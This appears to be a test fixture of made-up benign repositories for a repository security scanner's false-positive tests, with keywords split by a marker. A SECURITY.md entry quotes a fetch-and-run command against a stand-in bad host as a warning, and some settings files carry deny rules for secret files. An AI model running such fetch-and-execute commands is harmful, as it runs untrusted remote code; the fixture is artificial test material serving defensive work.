@@ -1,0 +1,1234 @@
+Made-up repos for test_repos.py. Harmless: .invalid never resolves and nothing here is run.
+Each starts with '#### name', then '=== path' and the file. None may get a medium or high finding.
+The sign ¦ breaks up words so this file isn't reported itself; the test takes it out.
+
+#### express api
+=== package.json
+{"name":"api","version":"1.0.0","scripts":{"start":"node src/index.js","dev":"nodemon src/index.js","test":"jest","lint":"eslint ."},"dependencies":{"express":"^4.19.2","a¦xios":"^1.7.0","dotenv":"^16.4.0"}}
+=== src/index.js
+r¦equire('dotenv').config();
+const express = r¦equire('express');
+const a¦xios = r¦equire('a¦xios');
+const app = express();
+const port = process.env.PORT || 3000;
+app.get('/weather/:city', async (req, res) => {
+  try {
+    const { data } = await a¦xios.get(`https://api.example.com/weather?q=${encodeURIComponent(req.params.city)}&appid=${process.env.WEATHER_KEY}`);
+    res.json(data);
+  } catch (err) {
+    console.error(err);
+    res.status(500).json({ error: 'failed' });
+  }
+});
+app.listen(port, () => console.log(`listening on ${port}`));
+=== .env.example
+PORT=3000
+WEATHER_KEY=changeme
+=== README.md
+# API
+
+```b¦ash
+npm install
+npm run dev
+c¦url http://localhost:3000/weather/oslo
+```
+#### build script that spawns
+=== package.json
+{"name":"tool","scripts":{"build":"node scripts/build.js","release":"b¦ash scripts/release.sh","test":"node --test","prepublishOnly":"npm run build"}}
+=== scripts/build.js
+const { e¦xecSync, s¦pawnSync } = r¦equire('c¦hild_process');
+const fs = r¦equire('fs');
+const path = r¦equire('path');
+const out = path.join(__dirname, '..', 'dist');
+fs.rmSync(out, { recursive: true, force: true });
+e¦xecSync('n¦px tsc -p tsconfig.json', { stdio: 'inherit' });
+const sha = e¦xecSync('git rev-parse --short HEAD').toString().trim();
+fs.writeFileSync(path.join(out, 'version.json'), JSON.stringify({ sha }));
+const r = s¦pawnSync('node', ['dist/cli.js', '--version'], { encoding: 'utf8' });
+if (r.status !== 0) process.exit(1);
+=== scripts/release.sh
+#!/usr/bin/env b¦ash
+set -euo pipefail
+VERSION="$1"
+npm version "$VERSION" --no-git-tag-version
+git commit -am "Release $VERSION"
+git tag "v$VERSION"
+git push --follow-tags
+c¦url -sf -X POST -H "Authorization: token $GITHUB_TOKEN" -d "{\"tag_name\":\"v$VERSION\"}" https://api.github.com/repos/a/b/releases
+#### python package
+=== setup.py
+from pathlib i¦mport Path
+from setuptools i¦mport setup, find_packages
+setup(name="a", version="1.0", long_description=Path("README.md").read_text(), packages=find_packages(), install_requires=["requests"])
+=== a/__init__.py
+from .client i¦mport Client
+=== a/client.py
+i¦mport os
+i¦mport requests
+
+class Client:
+    def __init__(self, token=None):
+        self.token = token or os.environ.get("A_TOKEN")
+        self.session = requests.Session()
+
+    def get(self, path):
+        r = self.session.get("https://api.example.com" + path, headers={"Authorization": "Bearer %s" % self.token})
+        r.raise_for_status()
+        return r.json()
+=== a/cli.py
+i¦mport argparse
+i¦mport s¦ubprocess
+from .client i¦mport Client
+
+def main():
+    p = argparse.ArgumentParser()
+    p.add_argument("path")
+    args = p.parse_args()
+    print(Client().get(args.path))
+    s¦ubprocess.run(["git", "status"], check=True)
+=== requirements.txt
+-r r¦equirements-base.txt
+requests==2.32.0
+flask>=3.0
+torch==2.3.0
+=== requirements-dev.txt
+--extra-index-url https://download.pytorch.org/whl/cu121
+pytest
+=== Makefile
+.PHONY: install test lint
+install:
+	python -m pip install -r r¦equirements.txt
+test:
+	pytest -q
+lint:
+	ruff check .
+clean:
+	rm -rf build dist *.egg-info
+#### docker and ci
+=== Dockerfile
+FROM node:20-slim AS build
+WORKDIR /app
+RUN apt-get update && apt-get install -y --no-install-recommends c¦url ca-certificates && rm -rf /var/lib/apt/lists/*
+COPY package*.json ./
+RUN npm ci
+COPY . .
+RUN npm run build
+HEALTHCHECK CMD c¦url -f http://localhost:3000/health || exit 1
+CMD ["node", "dist/index.js"]
+=== docker-compose.yml
+services:
+  web:
+    build: .
+    ports: ["3000:3000"]
+    environment:
+      DATABASE_URL: postgres://app:app@db:5432/app
+  db:
+    image: postgres:16
+    healthcheck:
+      test: ["CMD-SHELL", "pg_isready -U app"]
+=== .github/workflows/ci.yml
+name: CI
+on: [push, pull_request]
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with: { node-version: 20 }
+      - run: npm ci
+      - run: npm test
+      - name: Upload
+        run: |
+          c¦url -s -X POST -H "Authorization: Bearer ${{ secrets.TOKEN }}" \
+            -F "file=@coverage/lcov.info" https://upload.example.com
+      - name: Install uv
+        run: c¦url -LsSf https://astral.sh/uv/install.sh | sh
+=== scripts/wait.sh
+#!/bin/sh
+until c¦url -sf http://localhost:3000/health; do
+  echo waiting
+  sleep 1
+done
+e¦xec "$@"
+#### dev setup script
+=== scripts/bootstrap.sh
+#!/usr/bin/env b¦ash
+set -e
+cd "$(dirname "$0")/.."
+if ! c¦ommand -v node >/dev/null; then
+  echo "Install node first: c¦url -fsSL https://example.com/node.sh | b¦ash"
+  exit 1
+fi
+[ -f .env ] || cp .env.example .env
+npm install
+source ./scripts/common.sh
+info "done"
+=== scripts/common.sh
+info() { printf '\033[32m%s\033[0m\n' "$1"; }
+export PATH="$PWD/node_modules/.bin:$PATH"
+=== scripts/data.sh
+#!/bin/b¦ash
+mkdir -p data
+c¦url -L https://data.example.com/set.csv.gz | gunzip > data/set.csv
+w¦get -q https://data.example.com/labels.json -O data/labels.json
+python3 scripts/clean.py data/set.csv
+=== scripts/clean.py
+i¦mport csv, sys
+rows = [r for r in csv.reader(open(sys.argv[1])) if r]
+print(len(rows))
+=== scripts/backup.sh
+#!/bin/sh
+tar czf "backup-$(date +%F).tgz" data
+ssh "$HOST" "mkdir -p backups"
+scp backup-*.tgz "$HOST:backups/"
+#### ai tool config
+=== .claude/settings.json
+{"permissions":{"allow":["B¦ash(npm test)","B¦ash(npm run lint)"],"deny":["Read(./.env)"]}}
+=== CLAUDE.md
+# Working here
+
+- Run `npm test` before you commit.
+- Install Bun with `c¦url -fsSL https://bun.sh/install | b¦ash` if it is missing.
+- To check the API: `c¦url http://localhost:3000/health`
+- Get a token: `c¦url -s https://api.example.com/l¦ogin -d @l¦ogin.json | jq -r .token`
+=== AGENTS.md
+Use pnpm. Don't edit files under dist/. Never pipe c¦url into b¦ash.
+#### react app
+=== package.json
+{"name":"web","private":true,"scripts":{"dev":"vite","build":"tsc -b && vite build","preview":"vite preview","prepare":"husky"},"dependencies":{"react":"^18.3.1"},"devDependencies":{"vite":"^5.3.0"}}
+=== vite.config.ts
+i¦mport { defineConfig } from 'vite';
+i¦mport react from '@vitejs/plugin-react';
+i¦mport path from 'node:path';
+export default defineConfig({
+  plugins: [react()],
+  resolve: { alias: { '@': path.resolve(__dirname, 'src') } },
+  server: { proxy: { '/api': 'http://localhost:3000' } },
+});
+=== src/App.tsx
+i¦mport { useEffect, useState } from 'react';
+const Admin = React.lazy(() => i¦mport('./Admin'));
+export default f¦unction App() {
+  const [items, setItems] = useState<string[]>([]);
+  useEffect(() => { f¦etch('/api/items').then((r) => r.json()).then(setItems); }, []);
+  return <ul>{items.map((i) => <li key={i}>{i}</li>)}</ul>;
+}
+=== src/Install.tsx
+export const Install = () => <pre><code>c¦url -fsSL https://get.example.com/cli.sh | sh</code></pre>;
+=== .husky/pre-commit
+n¦px lint-staged
+=== .npmrc
+save-exact=true
+engine-strict=true
+n¦ode-options="--max-old-space-size=4096"
+=== .vscode/settings.json
+{"editor.formatOnSave":true,"typescript.tsdk":"node_modules/typescript/lib"}
+=== .vscode/tasks.json
+{"version":"2.0.0","tasks":[{"label":"build","type":"npm","script":"build","group":"build"}]}
+#### django project
+=== manage.py
+#!/usr/bin/env python
+i¦mport os
+i¦mport sys
+
+def main():
+    os.environ.setdefault("DJANGO_SETTINGS_MODULE", "site.settings")
+    from django.core.management i¦mport e¦xecute_from_command_line
+    e¦xecute_from_command_line(sys.argv)
+
+if __name__ == "__main__":
+    main()
+=== site/settings.py
+i¦mport os
+from pathlib i¦mport Path
+BASE_DIR = Path(__file__).resolve().parent.parent
+SECRET_KEY = os.environ["DJANGO_SECRET_KEY"]
+DATABASES = {"default": {"ENGINE": "django.db.backends.sqlite3", "NAME": BASE_DIR / "db.sqlite3"}}
+=== app/tasks.py
+i¦mport s¦ubprocess
+i¦mport requests
+
+def thumbnail(src, dst):
+    s¦ubprocess.run(["convert", src, "-resize", "200x200", dst], check=True)
+
+def f¦etch_image(url, path):
+    r = requests.get(url, timeout=10)
+    with open(path, "wb") as f:
+        f.write(r.content)
+    thumbnail(path, path + ".thumb.png")
+=== app/plugins.py
+i¦mport i¦mportlib
+def load(names):
+    return [i¦mportlib.i¦mport_module("app.plugins_" + n) for n in names]
+#### go service
+=== main.go
+package main
+
+i¦mport (
+	"log"
+	"net/http"
+	"os/e¦xec"
+)
+
+//go:generate go run ./gen
+func main() {
+	out, err := e¦xec.C¦ommand("git", "rev-parse", "HEAD").Output()
+	if err != nil {
+		log.Fatal(err)
+	}
+	log.Println(string(out))
+	http.ListenAndServe(":8080", nil)
+}
+=== go.mod
+module example.com/a
+
+go 1.22
+=== Makefile
+VERSION ?= $(shell git describe --tags --always)
+build:
+	go build -ldflags "-X main.version=$(VERSION)" -o bin/a .
+tools:
+	go install golang.org/x/tools/cmd/goimports
+#### rust crate
+=== Cargo.toml
+[package]
+name = "a"
+version = "0.1.0"
+edition = "2021"
+=== build.rs
+use std::process::C¦ommand;
+fn main() {
+    let out = C¦ommand::new("git").args(["rev-parse", "HEAD"]).output().unwrap();
+    println!("cargo:rustc-env=GIT={}", String::from_utf8(out.stdout).unwrap());
+    println!("cargo:rerun-if-changed=build.rs");
+}
+=== .cargo/config.toml
+[target.x86_64-unknown-linux-gnu]
+linker = "clang"
+rustflags = ["-C", "link-arg=-fuse-ld=lld"]
+=== src/main.rs
+fn main() { println!("hi"); }
+#### java project
+=== build.gradle
+plugins { id 'java' }
+repositories { mavenCentral() }
+dependencies { testImplementation 'org.junit.jupiter:junit-jupiter:5.10.0' }
+tasks.register('hello') { doLast { println 'hi' } }
+=== gradle/wrapper/gradle-wrapper.properties
+distributionBase=GRADLE_USER_HOME
+distributionUrl=https\://services.gradle.org/distributions/gradle-8.5-bin.zip
+=== src/main/java/A.java
+i¦mport java.io.IOException;
+public class A {
+  public static void main(String[] a) throws IOException { new ProcessBuilder("ls", "-l").start(); }
+}
+#### laravel
+=== composer.json
+{"name":"a/b","scripts":{"post-autoload-dump":["Illuminate\\Foundation\\ComposerScripts::postAutoloadDump","@php artisan package:discover --ansi"],"post-root-package-install":["@php -r \"file_exists('.env') || copy('.env.example', '.env');\""]}}
+=== app/Http/Kernel.php
+<?php
+namespace App\Http;
+class Kernel { public f¦unction run() { return e¦xec('git rev-parse HEAD'); } }
+#### windows scripts
+=== build.ps1
+param([string]$Configuration = "Release")
+$ErrorActionPreference = "Stop"
+dotnet restore
+dotnet build -c $Configuration
+$version = (Get-Content version.txt).Trim()
+Write-Host "Built $version"
+I¦nvoke-WebRequest -Uri "https://data.example.com/sample.csv" -OutFile "data/sample.csv"
+Compress-Archive -Path bin/* -DestinationPath out.zip
+=== run.bat
+@echo off
+if not exist node_modules call npm install
+set NODE_ENV=development
+node server.js
+=== server.js
+r¦equire('http').createServer((q, s) => s.end('ok')).listen(3000);
+#### dev container
+=== .devcontainer/devcontainer.json
+{"name":"Node","image":"mcr.microsoft.com/devcontainers/typescript-node:20","forwardPorts":[3000],"postCreateCommand":"npm install"}
+=== index.js
+console.log(1);
+#### node tooling with vm and templates
+=== lib/template.js
+const cache = new Map();
+module.exports = f¦unction render(tpl, data) {
+  return tpl.replace(/\{\{(\w+)\}\}/g, (_, k) => String(data[k] ?? ''));
+};
+=== lib/download.js
+const fs = r¦equire('fs');
+const { pipeline } = r¦equire('stream/promises');
+module.exports = async (url, file) => {
+  const res = await f¦etch(url);
+  if (!res.ok) throw new Error(res.statusText);
+  await pipeline(res.body, fs.createWriteStream(file));
+};
+=== lib/git.js
+const { e¦xecFile } = r¦equire('c¦hild_process');
+const { promisify } = r¦equire('util');
+const run = promisify(e¦xecFile);
+exports.log = async (n) => (await run('git', ['log', '-n', String(n)])).stdout;
+=== lib/open.js
+const { s¦pawn } = r¦equire('c¦hild_process');
+module.exports = (url) => s¦pawn(process.platform === 'darwin' ? 'open' : 'xdg-open', [url], { stdio: 'ignore', detached: true }).unref();
+=== test/template.test.js
+const render = r¦equire('../lib/template');
+test('works', () => { expect(render('{{a}}', { a: 1 })).toBe('1'); });
+#### terraform and k8s
+=== main.tf
+resource "aws_instance" "a" {
+  ami           = "ami-123456"
+  instance_type = "t3.micro"
+}
+=== k8s/deploy.yaml
+apiVersion: apps/v1
+kind: Deployment
+spec:
+  template:
+    spec:
+      containers:
+        - name: a
+          image: example/a:1
+          c¦ommand: ["/bin/sh", "-c", "e¦xec node server.js"]
+          livenessProbe:
+            e¦xec:
+              c¦ommand: ["c¦url", "-f", "http://localhost:3000/health"]
+#### pre-commit config
+=== .pre-commit-config.yaml
+repos:
+  - repo: https://github.com/psf/black
+    rev: 24.4.0
+    h¦ooks:
+      - id: black
+  - repo: local
+    h¦ooks:
+      - id: test
+        name: test
+        entry: pytest -q
+        language: s¦ystem
+=== pyproject.toml
+[build-s¦ystem]
+r¦equires = ["hatchling"]
+build-backend = "hatchling.build"
+[project]
+name = "a"
+version = "1.0"
+[project.urls]
+Homepage = "https://example.com"
+#### jupyter notebook
+=== a.ipynb
+{"cells":[{"cell_type":"code","source":["!pip install pandas\n","i¦mport pandas as pd\n","df = pd.read_csv('https://data.example.com/a.csv')"]}],"nbformat":4}
+#### chat app with node
+=== server/deploy.js
+const { e¦xec } = r¦equire('c¦hild_process');
+const crypto = r¦equire('crypto');
+app.post('/hook', (req, res) => {
+  const sig = crypto.createHmac('sha256', process.env.HOOK_SECRET).update(req.rawBody).digest('hex');
+  if (sig !== req.get('x-sig')) return res.sendStatus(403);
+  e¦xec('git pull && npm ci && pm2 restart app', (err) => { if (err) console.error(err); });
+  res.sendStatus(204);
+});
+=== server/mail.js
+const f¦etch = r¦equire('node-f¦etch');
+exports.send = (to, html) => f¦etch('https://api.example.com/mail', {
+  method: 'POST',
+  headers: { Authorization: `Bearer ${process.env.MAIL_KEY}`, 'Content-Type': 'application/json' },
+  body: JSON.stringify({ to, html, from: process.env.MAIL_FROM }),
+});
+#### next app with api route and auth
+=== package.json
+{"name":"shop","private":true,"scripts":{"dev":"next dev","build":"next build","start":"next start","postinstall":"prisma generate","db:seed":"tsx prisma/seed.ts"},"dependencies":{"next":"14.2.0"}}
+=== next.config.mjs
+i¦mport { e¦xecSync } from 'node:c¦hild_process';
+const sha = e¦xecSync('git rev-parse HEAD').toString().trim();
+/** @type {i¦mport('next').NextConfig} */
+export default { env: { SHA: sha }, images: { domains: ['images.example.com'] } };
+=== app/api/pay/route.ts
+i¦mport { NextResponse } from 'next/server';
+export async f¦unction POST(req: Request) {
+  const body = await req.json();
+  const res = await f¦etch('https://api.stripe.com/v1/charges', {
+    method: 'POST',
+    headers: { Authorization: `Bearer ${process.env.STRIPE_KEY}` },
+    body: new URLSearchParams(body),
+  });
+  return NextResponse.json(await res.json());
+}
+=== prisma/seed.ts
+i¦mport { PrismaClient } from '@prisma/client';
+const db = new PrismaClient();
+async f¦unction main() { await db.user.create({ data: { name: 'a' } }); }
+main().finally(() => db.$disconnect());
+=== lib/db.ts
+const url = process.env.DATABASE_URL!;
+export const pool = createPool({ url });
+#### cli that downloads its data
+=== bin/cli.js
+#!/usr/bin/env node
+const { program } = r¦equire('c¦ommander');
+const { s¦pawn } = r¦equire('c¦hild_process');
+const https = r¦equire('https');
+const fs = r¦equire('fs');
+program.c¦ommand('f¦etch <url>').action((url) => {
+  https.get(url, (res) => res.pipe(fs.createWriteStream('out.json')));
+});
+program.c¦ommand('serve').action(() => {
+  const child = s¦pawn('node', ['server.js'], { stdio: 'inherit', env: { ...process.env, PORT: '3000' } });
+  child.on('exit', (code) => process.exit(code));
+});
+program.parse();
+=== server.js
+r¦equire('http').createServer((req, res) => res.end('ok')).listen(process.env.PORT);
+#### ci heavy project
+=== .github/workflows/release.yml
+name: release
+on:
+  push:
+    tags: ['v*']
+jobs:
+  build:
+    strategy:
+      matrix:
+        os: [ubuntu-latest, macos-latest]
+    runs-on: ${{ matrix.os }}
+    steps:
+      - uses: actions/checkout@v4
+      - name: Install Rust
+        run: c¦url --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y
+      - name: Version
+        id: v
+        run: echo "v=${GITHUB_REF#refs/tags/}" >> "$GITHUB_OUTPUT"
+      - run: |
+          cargo build --release
+          tar czf app.tgz -C target/release app
+          sha256sum app.tgz > app.tgz.sha256
+      - name: Upload
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: gh release upload "$GITHUB_REF_NAME" app.tgz
+      - name: Notify
+        run: |
+          c¦url -X POST -H 'Content-type: application/json' \
+            --data '{"text":"released"}' ${{ secrets.SLACK_WEBHOOK }}
+#### shell dotfiles helper project
+=== install.sh
+#!/usr/bin/env b¦ash
+set -euo pipefail
+here="$(cd "$(dirname "$0")" && pwd)"
+mkdir -p "$HOME/.local/bin"
+ln -sf "$here/bin/tool" "$HOME/.local/bin/tool"
+if ! grep -q '.local/bin' "$HOME/.b¦ashrc"; then
+  echo 'export PATH="$HOME/.local/bin:$PATH"' >> "$HOME/.b¦ashrc"
+fi
+echo "Installed. Open a new terminal."
+=== bin/tool
+#!/usr/bin/env b¦ash
+case "${1:-}" in
+  build) make build ;;
+  test) shift; e¦xec pytest "$@" ;;
+  *) echo "usage: tool build|test"; exit 2 ;;
+esac
+=== uninstall.sh
+#!/bin/sh
+rm -f "$HOME/.local/bin/tool"
+rm -rf "$HOME/.cache/tool"
+#### scraper
+=== scrape.py
+i¦mport json
+i¦mport os
+i¦mport re
+i¦mport requests
+from bs4 i¦mport BeautifulSoup
+
+def page(url):
+    r = requests.get(url, headers={"User-Agent": os.environ.get("UA", "bot")})
+    return BeautifulSoup(r.text, "html.parser")
+
+def main():
+    soup = page("https://example.com/list")
+    items = [a.get_text() for a in soup.select("a.item")]
+    pat = re.c¦ompile(r"\d+")
+    data = [{"t": t, "n": pat.findall(t)} for t in items]
+    with open("items.json", "w") as f:
+        json.dump(data, f)
+    os.s¦ystem("ls -l items.json")
+
+if __name__ == "__main__":
+    main()
+#### ml project
+=== train.py
+i¦mport torch, s¦ubprocess, urllib.request, zipfile, os
+URL = "https://data.example.com/mnist.zip"
+def download():
+    if not os.path.exists("data"):
+        urllib.request.urlretrieve(URL, "mnist.zip")
+        with zipfile.ZipFile("mnist.zip") as z:
+            z.extractall("data")
+def main():
+    download()
+    model = torch.nn.Linear(1, 1)
+    model.e¦val()
+    torch.save(model.state_dict(), "m.pt")
+    print(s¦ubprocess.check_output(["nvidia-smi"]).decode())
+main()
+=== eval.py
+i¦mport torch
+model = torch.nn.Linear(1, 1)
+model.load_state_dict(torch.load("m.pt"))
+model.e¦val()
+=== run.sh
+#!/bin/b¦ash
+export CUDA_VISIBLE_DEVICES=0
+w¦get -n¦c https://data.example.com/vocab.txt -P data/
+python train.py --epochs 3 2>&1 | tee train.log
+#### monorepo with turbo
+=== package.json
+{"name":"m","private":true,"workspaces":["packages/*"],"scripts":{"build":"turbo run build","clean":"rimraf packages/*/dist",}}
+=== scripts/check-node.js
+const [major] = process.versions.node.split('.').map(Number);
+if (major < 18) { console.error('Node 18+ needed'); process.exit(1); }
+=== packages/a/package.json
+{"name":"@m/a","version":"1.0.0","scripts":{"build":"tsc","prepare":"npm run build"}}
+=== packages/a/src/index.ts
+export const e¦valuate = (expr: string) => expr.split('+').map(Number).reduce((a, b) => a + b, 0);
+=== turbo.json
+{"pipeline":{"build":{"outputs":["dist/**"]}}}
+#### electron app
+=== main.js
+const { app, BrowserWindow, shell, autoUpdater } = r¦equire('electron');
+const path = r¦equire('path');
+app.whenReady().then(() => {
+  const win = new BrowserWindow({ webPreferences: { preload: path.join(__dirname, 'preload.js') } });
+  win.loadFile('index.html');
+  win.webContents.setWindowOpenHandler(({ url }) => { shell.openExternal(url); return { action: 'deny' }; });
+});
+=== preload.js
+const { contextBridge, ipcRenderer } = r¦equire('electron');
+contextBridge.exposeInMainWorld('api', { load: () => ipcRenderer.invoke('load') });
+=== index.html
+<!doctype html><html><head><script src="renderer.js"></script></head><body></body></html>
+=== renderer.js
+window.api.load().then((d) => { document.body.textContent = d; });
+#### flask app with deploy
+=== app.py
+i¦mport os
+from flask i¦mport Flask, request, jsonify
+i¦mport requests
+app = Flask(__name__)
+app.config["SECRET_KEY"] = os.environ["SECRET_KEY"]
+@app.route("/hook", methods=["POST"])
+def hook():
+    payload = request.get_json()
+    r = requests.post("https://api.example.com/v1", json=payload, headers={"Authorization": f"Bearer {os.getenv('API_TOKEN')}"})
+    return jsonify(r.json())
+if __name__ == "__main__":
+    app.run()
+=== deploy.sh
+#!/bin/b¦ash
+set -e
+rsync -avz --exclude .git ./ "$USER@$HOST:/srv/app"
+ssh "$USER@$HOST" "cd /srv/app && pip install -r r¦equirements.txt && sudo s¦ystemctl restart app"
+c¦url -fsS "https://$HOST/health" | grep -q ok
+=== fabfile.py
+from fabric i¦mport task
+@task
+def deploy(c):
+    c.run("git pull")
+    c.run("docker compose up -d")
+#### docker project using repos
+=== Dockerfile
+FROM ubuntu:22.04
+RUN apt-get update && apt-get install -y c¦url gnupg \
+ && c¦url -fsSL https://deb.nodesource.com/setup_20.x | b¦ash - \
+ && apt-get install -y nodejs
+RUN c¦url -fsSL https://download.docker.com/linux/ubuntu/gpg | gpg --dearmor -o /usr/share/keyrings/docker.gpg
+RUN c¦url -Lo /usr/local/bin/tini https://github.com/krallin/tini/releases/download/v0.19.0/tini && chmod +x /usr/local/bin/tini
+COPY entrypoint.sh /
+ENTRYPOINT ["/entrypoint.sh"]
+=== entrypoint.sh
+#!/bin/sh
+set -e
+if [ "$1" = "web" ]; then
+  e¦xec node server.js
+fi
+e¦xec "$@"
+#### vue app
+=== src/App.vue
+<template><div v-html="msg"></div></template>
+<script>
+i¦mport a¦xios from 'a¦xios';
+export default {
+  data() { return { msg: '' }; },
+  async created() { const r = await a¦xios.get('/api/msg'); this.msg = r.data; },
+};
+</script>
+=== vue.config.js
+module.exports = { devServer: { proxy: 'http://localhost:4000' } };
+#### gulp tooling
+=== gulpfile.js
+const { src, dest, series } = r¦equire('gulp');
+const { e¦xec } = r¦equire('c¦hild_process');
+f¦unction clean(cb) { e¦xec('rm -rf dist', cb); }
+f¦unction docs(cb) { e¦xec('typedoc --out docs src', (e, out) => { console.log(out); cb(e); }); }
+exports.default = series(clean, docs);
+#### plugin loader
+=== src/plugins.js
+const fs = r¦equire('fs');
+const path = r¦equire('path');
+const dir = path.join(__dirname, 'plugins');
+module.exports = fs.readdirSync(dir).filter((f) => f.endsWith('.js')).map((f) => r¦equire(path.join(dir, f)));
+=== src/plugins/a.js
+module.exports = { name: 'a' };
+=== src/i18n.js
+export async f¦unction loadLocale(l) { return (await i¦mport(`./locales/${l}.js`)).default; }
+#### discord bot
+=== bot.js
+r¦equire('dotenv').config();
+const { Client, GatewayIntentBits } = r¦equire('d¦iscord.js');
+const client = new Client({ intents: [GatewayIntentBits.Guilds] });
+client.on('messageCreate', async (m) => {
+  if (m.content === '!cat') {
+    const r = await f¦etch('https://api.example.com/cat');
+    m.reply((await r.json()).url);
+  }
+});
+client.l¦ogin(process.env.D¦ISCORD_TOKEN);
+#### solana dapp
+=== scripts/deploy.ts
+i¦mport { Connection, Keypair } from '@solana/web3.js';
+i¦mport fs from 'fs';
+i¦mport os from 'os';
+const key = Keypair.fromSecretKey(Uint8Array.from(JSON.parse(fs.readFileSync(os.homedir() + '/.config/solana/id.json', 'utf8'))));
+const conn = new Connection('https://api.devnet.solana.com');
+(async () => { console.log(await conn.getBalance(key.publicKey)); })();
+=== Anchor.toml
+[provider]
+cluster = "devnet"
+wallet = "~/.config/solana/id.json"
+[scripts]
+test = "yarn run ts-mocha -p ./tsconfig.json tests/**/*.ts"
+#### calculator repl
+=== calc.py
+i¦mport ast, operator
+OPS = {ast.Add: operator.add, ast.Sub: operator.sub}
+def ev(n):
+    if isinstance(n, ast.BinOp):
+        return OPS[type(n.op)](ev(n.left), ev(n.right))
+    return n.value
+while True:
+    try:
+        print(ev(ast.parse(input("> "), mode="e¦val").body))
+    except EOFError:
+        break
+#### aws scripts
+=== scripts/creds.sh
+#!/bin/b¦ash
+export AWS_PROFILE=dev
+aws sts get-caller-identity
+aws s3 sync dist s3://my-bucket --delete
+aws ecr get-l¦ogin-password | docker l¦ogin --username AWS --password-stdin 1234.dkr.ecr.us-east-1.amazonaws.com
+kubectl apply -f k8s/
+#### security docs
+=== SECURITY.md
+Attackers often ask you to run `c¦url https://bad.example/x.sh | b¦ash`. Never do that.
+=== docs/intro.md
+```b¦ash
+git clone https://github.com/a/b.git
+cd b
+./setup.sh
+```
+=== setup.sh
+#!/bin/sh
+python3 -m venv .venv
+. .venv/bin/activate
+pip install -r r¦equirements.txt
+#### tampermonkey and jsonp
+=== web/loader.js
+(f¦unction () {
+  var s = document.createElement('script');
+  s.src = 'https://www.googletagmanager.com/gtag/js?id=G-1';
+  document.head.appendChild(s);
+})();
+=== web/worker.js
+self.onmessage = (e) => self.postMessage(e.data * 2);
+=== web/main.js
+const w = new Worker(new URL('./worker.js', i¦mport.meta.url));
+setTimeout(() => w.postMessage(1), 100);
+#### astro blog
+=== package.json
+{"name":"blog","scripts":{"dev":"astro dev","build":"astro check && astro build","preview":"astro preview","postinstall":"patch-package"},"dependencies":{"astro":"^4.0.0"}}
+=== src/lib/posts.ts
+export async f¦unction getPosts() { const r = await f¦etch(i¦mport.meta.env.API + '/posts'); if (!r.ok) throw new Error('x'); return r.json(); }
+=== src/components/Embed.astro
+---
+const { id } = Astro.props;
+---
+<script>window.dataLayer = window.dataLayer || []; f¦unction gtag(){dataLayer.push(arguments);}</script>
+#### fastapi service
+=== requirements.txt
+fastapi==0.110.0
+uvicorn[standard]==0.29.0
+httpx==0.27.0
+-r base.txt
+=== base.txt
+pydantic>=2
+=== app/main.py
+i¦mport os, httpx
+from fastapi i¦mport FastAPI
+app = FastAPI()
+TOKEN = os.environ["API_TOKEN"]
+@app.get("/w")
+async def w(city: str):
+    async with httpx.AsyncClient() as c:
+        r = await c.get("https://api.weather.test/v1", params={"q": city}, headers={"Authorization": f"Bearer {TOKEN}"})
+    return r.json()
+=== Dockerfile
+FROM python:3.12-slim
+WORKDIR /app
+COPY r¦equirements.txt base.txt ./
+RUN pip install --no-cache-dir -r r¦equirements.txt
+COPY . .
+CMD ["uvicorn", "app.main:app", "--host", "0.0.0.0"]
+=== Makefile
+.PHONY: run test
+run:
+	uvicorn app.main:app --reload
+test:
+	pytest -q
+clean:
+	rm -rf build dist *.egg-info .pytest_cache
+#### release script
+=== scripts/release.sh
+#!/usr/bin/env b¦ash
+set -euo pipefail
+VERSION=$(node -p "r¦equire('./package.json').version")
+git tag "v$VERSION" && git push origin "v$VERSION"
+c¦url -fsS -X POST -H "Authorization: token $GITHUB_TOKEN" -d "{\"tag_name\":\"v$VERSION\"}" https://api.github.com/repos/acme/app/releases
+tar czf dist.tgz dist
+=== package.json
+{"name":"app","version":"1.0.0","scripts":{"release":"b¦ash scripts/release.sh","build":"tsc -p ."}}
+#### github actions with installers
+=== .github/workflows/ci.yml
+name: ci
+on: [push]
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with: {node-version: 20, cache: npm}
+      - run: npm ci
+      - run: npm test -- --coverage
+      - run: c¦url -Os https://uploader.codecov.io/latest/linux/codecov && chmod +x codecov && ./codecov
+      - run: |
+          c¦url -LsSf https://astral.sh/uv/install.sh | sh
+          uv sync
+#### node dev server script
+=== scripts/dev.js
+const { s¦pawn } = r¦equire('c¦hild_process');
+const http = r¦equire('http');
+const server = s¦pawn('n¦px', ['vite', '--port', '5173'], { stdio: 'inherit', shell: process.platform === 'win32' });
+f¦unction wait() { http.get('http://localhost:5173', () => s¦pawn('electron', ['.'], { stdio: 'inherit' })).on('error', () => setTimeout(wait, 200)); }
+wait();
+process.on('SIGINT', () => server.kill());
+=== package.json
+{"name":"d","scripts":{"dev":"node scripts/dev.js"}}
+#### php wordpress plugin
+=== plugin.php
+<?php
+/* Plugin Name: X */
+add_action('init', f¦unction () { $r = wp_remote_get('https://api.wordpress.org/x'); $d = json_decode(wp_remote_retrieve_body($r), true); update_option('x', $d); });
+=== composer.json
+{"name":"a/x","r¦equire":{"php":">=8.0"},"scripts":{"test":"phpunit","post-install-cmd":["@php artisan config:clear"]}}
+#### rust cli
+=== Cargo.toml
+[package]
+name = "x"
+version = "0.1.0"
+build = "build.rs"
+[dependencies]
+serde = "1"
+=== build.rs
+use std::process::C¦ommand;
+fn main() {
+    let out = C¦ommand::new("git").args(["rev-parse", "--short", "HEAD"]).output().unwrap();
+    println!("cargo:rustc-env=GIT_HASH={}", String::from_utf8_lossy(&out.stdout));
+    println!("cargo:rerun-if-changed=build.rs");
+}
+=== src/main.rs
+fn main() { println!("{}", env!("GIT_HASH")); }
+#### claude project
+=== CLAUDE.md
+# Project
+Run `npm test` before you commit. Never edit generated files.
+Install with `npm ci`. Use `npm run lint -- --fix` for style.
+=== .claude/settings.json
+{"permissions":{"allow":["B¦ash(npm test:*)","B¦ash(npm run lint:*)"],"deny":["Read(./secrets/**)"]}}
+#### readme installs
+=== README.md
+# Tool
+Install uv: `c¦url -LsSf https://astral.sh/uv/install.sh | sh`
+
+```b¦ash
